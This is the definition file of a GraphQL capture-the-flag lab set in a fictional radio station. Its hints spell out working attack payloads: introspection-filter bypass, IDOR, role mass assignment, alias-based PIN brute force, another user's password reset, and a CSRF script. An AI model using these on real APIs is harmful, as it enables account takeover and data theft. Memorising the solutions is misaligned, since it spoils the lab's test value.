@@ -1,0 +1,207 @@
+{
+ "id": "graphql",
+ "order": 210,
+ "title": "GraphQL",
+ "flag_prefix": "graphql",
+ "app": "Longwave",
+ "app_kind": "a community radio station with three GraphQL APIs",
+ "summary": "A radio station whose site, archive and studio each speak GraphQL: introspection, fields no page asks for, an unpublished episode, a schema closed by a text filter and one closed properly, a role in an input object, two doors to the same object, aliases against a rate limit, another listener's password, a mutation that arrives in a link, and a transmitter key behind all of it.",
+ "stack": [
+  "PHP 8.3",
+  "Apache",
+  "graphql-php 15",
+  "SQLite",
+  "headless Chromium"
+ ],
+ "compose": "graphql",
+ "services": [
+  {
+   "name": "Longwave",
+   "url": "http://127.0.0.1:8400"
+  },
+  {
+   "name": "Exploit server",
+   "url": "http://localhost:8401"
+  }
+ ],
+ "brief": [
+  "Longwave 104.2 is a community radio station. Its site, its tape archive and its studio each have a GraphQL API, and nothing is written into the pages: every page asks an API for what it shows.",
+  "A GraphQL client decides what it asks for. The server's job is to decide what each client may be given, field by field, and this one forgets in eleven different ways."
+ ],
+ "rules": [
+  "In scope: everything on 127.0.0.1:8400. The exploit server on localhost:8401 is your own site, for the one challenge that needs somebody else's browser.",
+  "Flags look like FLAG{graphql_xxxxxxxx} and are dealt again for every new container.",
+  "Three APIs: /graphql (the site), /archive/graphql and /studio/graphql. /about says how to send a query, and /console sends them from the browser.",
+  "Every query the site sends is written out in /assets/app.js. Start there.",
+  "Two challenges need one large request instead of thousands of small ones. The APIs read up to 2 MB.",
+  "Broke something? `docker compose restart graphql` puts the station's records back and removes the listeners who joined. Flags and progress are kept."
+ ],
+ "reference": "reference/index.html",
+ "challenges": [
+  {
+   "id": "schema",
+   "tier": "easy",
+   "points": 100,
+   "title": "What the site never asks",
+   "where": "/graphql",
+   "objective": "The site's API describes itself to anybody who asks. One of the things it can be asked is used by no page: notices for presenters and guests, with this week's code for the green room door.",
+   "hints": [
+    "GraphQL has a question about itself built in: { __schema { queryType { fields { name description } } } } lists everything that can be asked at the top level.",
+    "Compare that list with the queries in /assets/app.js. One name is in the list and not in the script.",
+    "curl -s -G http://127.0.0.1:8400/graphql --data-urlencode 'query={ greenRoom { notice } }'"
+   ],
+   "technique": "Introspection: a query the client never uses",
+   "ref": "#introspection"
+  },
+  {
+   "id": "fields",
+   "tier": "easy",
+   "points": 100,
+   "title": "More than the page shows",
+   "where": "/presenters",
+   "objective": "The presenters page shows a name and a few lines about each presenter. The Presenter type has more fields than that, and what is written on the engineer's key fob is not a number like the others.",
+   "hints": [
+    "The client chooses which fields come back. Ask the API which fields the type has: { __type(name: \"Presenter\") { fields { name description } } }",
+    "The page asks for name, bio and show. Ask for the rest as well.",
+    "curl -s -G http://127.0.0.1:8400/graphql --data-urlencode 'query={ presenters { name mobile keyFob } }'"
+   ],
+   "technique": "Excessive data exposure: fields the page does not request",
+   "ref": "#fields"
+  },
+  {
+   "id": "episode",
+   "tier": "easy",
+   "points": 100,
+   "title": "The hour that has not gone out",
+   "where": "/episode",
+   "objective": "Night Ferry recorded an hour with the harbour board that is embargoed until the board has voted. It is not on the show's page. Read its notes.",
+   "hints": [
+    "Open any episode and look at the address: episodes go by a catalogue number, and the page turns it into episode(number: ...).",
+    "List the numbers the site shows: { shows { title episodes { number } } }. They run in a row, with one gap.",
+    "curl -s -G http://127.0.0.1:8400/graphql --data-urlencode 'query={ episode(number: 43) { title published notes } }'"
+   ],
+   "technique": "IDOR on an argument: an unpublished object by its number",
+   "ref": "#objects"
+  },
+  {
+   "id": "typed",
+   "tier": "medium",
+   "points": 200,
+   "title": "A closed schema",
+   "where": "/archive/graphql",
+   "objective": "The archive has an API of its own and refuses to describe it: a request that mentions __schema is turned away. Its page only lists recordings. Find what else the archive can be asked, and read why the tape of 2011 was withdrawn.",
+   "hints": [
+    "Send { __schema { queryType { name } } } to /archive/graphql and read the refusal. Then send { __typename }. The first one never reached the engine: something in front of it read the request as text.",
+    "__schema is one of two introspection fields. __type(name: \"...\") describes one type at a time, and the root type is nearly always called Query.",
+    "curl -s http://127.0.0.1:8400/archive/graphql -H 'Content-Type: application/json' -d '{\"query\": \"{ __type(name: \\\"Query\\\") { fields { name type { name kind ofType { name } } } } }\"}'   Then ask for the field the page does not use."
+   ],
+   "technique": "Introspection filter bypass: __type instead of __schema (or the word escaped as \\u005f\\u005fschema)",
+   "ref": "#closed"
+  },
+  {
+   "id": "suggest",
+   "tier": "medium",
+   "points": 200,
+   "title": "Did you mean",
+   "where": "/studio/graphql",
+   "objective": "In the studio's API introspection is disabled in the engine, and nothing gets around that. The page asks for the station, the rota and who is on air. Something was left behind from the day the stream was set up: find it and read the stream ingest key.",
+   "hints": [
+    "Misspell a field on purpose: { statio }. The error corrects you, because the engine suggests the real names that are close to what you typed.",
+    "So guess. Most APIs share a few words: user, users, staff, admin, config, settings, secret, secrets, debug. Send each one a letter short and see which ones are corrected.",
+    "{ secret } is corrected to secrets, { secrets } complains that it needs fields of its own, and { secrets { nam valu } } corrects those too. curl -s http://127.0.0.1:8400/studio/graphql -H 'Content-Type: application/json' -d '{\"query\": \"{ secrets { name value } }\"}'"
+   ],
+   "technique": "Rebuilding a schema from field suggestions when introspection is off",
+   "ref": "#suggestions"
+  },
+  {
+   "id": "register",
+   "tier": "medium",
+   "points": 200,
+   "title": "A role of your choosing",
+   "where": "/club",
+   "objective": "Producers find tomorrow's running order in the listeners' club. The form to join asks for a username and a password and makes you a listener. Join as a producer.",
+   "hints": [
+    "The form sends the register mutation with an input object. Ask the API what that object accepts: { __type(name: \"RegisterInput\") { inputFields { name type { name kind } } } }",
+    "It takes a role, and Role is an enum: its values are written without quotes. { __type(name: \"Role\") { enumValues { name } } } lists them.",
+    "curl -s -c /tmp/longwave.txt http://127.0.0.1:8400/graphql -H 'Content-Type: application/json' -d '{\"query\": \"mutation { register(input: {username: \\\"me2026\\\", password: \\\"Sunday-2026x\\\", role: PRODUCER}) { listener { role } } }\"}'; curl -s -b /tmp/longwave.txt -G http://127.0.0.1:8400/graphql --data-urlencode 'query={ runningOrder }'"
+   ],
+   "technique": "Mass assignment through an input object (role)",
+   "ref": "#mutations"
+  },
+  {
+   "id": "node",
+   "tier": "medium",
+   "points": 200,
+   "title": "Two doors to the same card",
+   "where": "/club",
+   "objective": "listener(id:) shows a membership card, and only to its owner. Quill, the producer of Night Ferry, has the combination of a locker written on the back of his card. Read it.",
+   "hints": [
+    "Find Quill's id first. The dedications wall is public and a dedication knows who sent it: { dedications { from { id username } } }. Decode an id as base64.",
+    "listener(id:) refuses you. But GraphQL checks access field by field, not type by type: look in the schema for every other way to arrive at a Listener.",
+    "node(id:) returns any object by its id, and a fragment says which fields to take when it turns out to be a Listener: curl -s -G http://127.0.0.1:8400/graphql --data-urlencode 'query={ node(id: \"TGlzdGVuZXI6Mg==\") { ... on Listener { username cardNote } } }'"
+   ],
+   "technique": "Broken field-level authorization: the same object through node(id:) or a nested field",
+   "ref": "#paths"
+  },
+  {
+   "id": "door",
+   "tier": "hard",
+   "points": 300,
+   "title": "Five tries a minute",
+   "where": "/studio",
+   "objective": "The studio door opens with a four-digit PIN, and the keypad allows five tries a minute. At that rate ten thousand PINs take a day and a half. Open the door before lunch.",
+   "hints": [
+    "Count what the keypad counts. Send openDoor twice in one request, each under a name of its own: mutation { a: openDoor(pin: \"0000\") { open } b: openDoor(pin: \"0001\") { open } }. How many tries did that use up?",
+    "A try is a request, and a request can hold as many aliases as you like. Ten thousand of them are 430 KB, and the API reads up to 2 MB.",
+    "Q=\"mutation { $(for n in $(seq -w 0 9999); do printf 'a%s: openDoor(pin: \"%s\") { open note } ' \"$n\" \"$n\"; done) }\"; printf '%s' \"$Q\" | python3 -c 'import json, sys; print(json.dumps({\"query\": sys.stdin.read()}))' | curl -s http://127.0.0.1:8400/studio/graphql -H 'Content-Type: application/json' -d @- | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Rate limit bypass with aliases: thousands of operations in one request",
+   "ref": "#batching"
+  },
+  {
+   "id": "takeover",
+   "tier": "hard",
+   "points": 300,
+   "title": "Somebody else's password",
+   "where": "/club",
+   "objective": "Hester has been a patron since the first broadcast, and the station sent her a reference for the harbour concert. It is in her inbox, and inbox only ever shows the inbox of whoever is signed in. Sign in as Hester.",
+   "hints": [
+    "Change your own email address in the club and look at what the page sends: updateListener(id: ..., input: {email: ...}). It names the listener by id.",
+    "The input object takes more than an email: { __type(name: \"ListenerInput\") { inputFields { name } } }. And Hester's id is on the dedications wall, like everybody's.",
+    "Signed in as yourself, send: mutation { updateListener(id: \"TGlzdGVuZXI6MQ==\", input: {password: \"Sunday-2026x\"}) { username } }   Then sign in as hester with that password and ask for { inbox { subject body } }."
+   ],
+   "technique": "Broken object level authorization on a mutation: another user's password by id",
+   "ref": "#mutations"
+  },
+  {
+   "id": "csrf",
+   "tier": "hard",
+   "points": 300,
+   "title": "A link for Dolores",
+   "where": "/club",
+   "objective": "Dolores produces Harbour Requests. Her account is protected: updateListener refuses to touch a producer from somebody else's session. She opens every link listeners send her, signed in to the club, and the code for the outside broadcast van is in her inbox.",
+   "hints": [
+    "changePassword changes the password of whoever is signed in and never asks for the old one. It has to come from Dolores's browser, with her cookie. The cookie is SameSite=Lax: it travels when she follows a link, not when another site posts a form.",
+    "This API also takes its query in the address: /graphql?query=... Send a mutation that way without signing in and read the answer. It was run.",
+    "Store a page on the exploit server (http://localhost:8401) that sends its visitor to the link, and deliver it to Dolores: <script>location = 'http://127.0.0.1:8400/graphql?query=' + encodeURIComponent('mutation { changePassword(newPassword: \"Sunday-2026x\") }')</script>   Then sign in as dolores."
+   ],
+   "technique": "CSRF over GraphQL: a mutation accepted over GET, carried by a Lax cookie",
+   "ref": "#csrf"
+  },
+  {
+   "id": "transmitter",
+   "tier": "final",
+   "points": 500,
+   "title": "The transmitter key",
+   "where": "/studio",
+   "objective": "The key to the transmitter hut is in the studio's API, for the engineer. The engineer's password cannot be reset from here. Ines, the station manager, is not an engineer, and you are not Ines. Read the transmitter key.",
+   "hints": [
+    "The studio page only uses login. Ask the API for the other mutations a sign-in usually comes with, such as forgotPassword and resetPassword: a wrong name is corrected, and a right one sent without arguments tells you which arguments it needs.",
+    "forgotPassword texts Ines a four-digit code, and resetPassword allows three tries per code. A try is a request, as at the door: send every code in one request, each under its own alias, and choose her password.",
+    "As Ines, { transmitter { key } } still says engineers only. That is one door. A transmitter belongs to a station, and the page already asks for { station { name frequency } }: misspell a field in there and see what else a station has."
+   ],
+   "technique": "Chain: suggestions on a closed schema, aliases against a per-request limit, and an unguarded nested path",
+   "ref": "#paths"
+  }
+ ]
+}
